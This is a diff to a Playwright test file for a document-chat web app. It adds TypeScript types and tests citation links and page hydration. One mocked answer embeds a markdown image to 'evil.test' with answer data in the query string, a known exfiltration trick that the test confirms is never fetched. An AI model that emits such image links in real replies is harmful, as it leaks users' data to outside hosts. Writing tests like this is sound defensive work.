@@ -1,9 +1,11 @@
 import { expect, test } from "@playwright/test";
 
+import type { ChatSSEEvent, ConversationRead, DocumentRead, Source } from "../types/api";
+
 import { json, openSite, type Api } from "./site";
 
 const NOW = "2026-01-15T10:00:00Z";
-const document = (n: number) => ({
+const document = (n: number): DocumentRead => ({
   id: `d${n}`,
   filename: `plik-${n}.pdf`,
   status: "indexed",
@@ -12,10 +14,11 @@ const document = (n: number) => ({
   created_at: NOW,
   updated_at: NOW,
 });
-const conversation = { id: "c1", title: "Pytanie o umowę", created_at: NOW, updated_at: NOW };
+const conversation: ConversationRead = { id: "c1", title: "Pytanie o umowę", created_at: NOW, updated_at: NOW };
 
 test("a page script that loads late does not break hydration", async ({ context }) => {
   // Without the Suspense boundary in app/layout.tsx about one load in five failed.
+  test.slow(); // 24 pages at once take longer than the usual limit on two cores
   const errors: string[] = [];
   await Promise.all(
     Array.from({ length: 24 }, async () => {
@@ -35,7 +38,7 @@ test("a page script that loads late does not break hydration", async ({ context 
 });
 
 test("a citation opens its source, and an image in an answer is never requested", async ({ page }) => {
-  const source = {
+  const source: Source = {
     document_id: "d1",
     filename: "umowa.pdf",
     page: 2,
@@ -44,18 +47,18 @@ test("a citation opens its source, and an image in an answer is never requested"
     score: 1,
     content: "Termin płatności wynosi 30 dni.",
   };
-  const events = [
-    ["conversation", { id: "c1" }],
-    ["delta", { content: "Masz 30 dni [umowa.pdf, s. 2]. ![x](https://evil.test/?q=30)" }],
-    ["sources", [source]],
-    ["done", { latency_ms: 5 }],
+  const events: ChatSSEEvent[] = [
+    { event: "conversation", data: { id: "c1" } },
+    { event: "delta", data: { content: "Masz 30 dni [umowa.pdf, s. 2]. ![x](https://evil.test/?q=30)" } },
+    { event: "sources", data: [source] },
+    { event: "done", data: { latency_ms: 5 } },
   ];
   const outside = await openSite(page, "open", {
     "GET /api/documents": json({ items: [document(1)], next_cursor: null }),
     "POST /api/chat": (route) =>
       route.fulfill({
         contentType: "text/event-stream",
-        body: events.map(([e, d]) => `event: ${e}\ndata: ${JSON.stringify(d)}\n\n`).join(""),
+        body: events.map((e) => `event: ${e.event}\ndata: ${JSON.stringify(e.data)}\n\n`).join(""),
       }),
   });
   await page.goto("/");
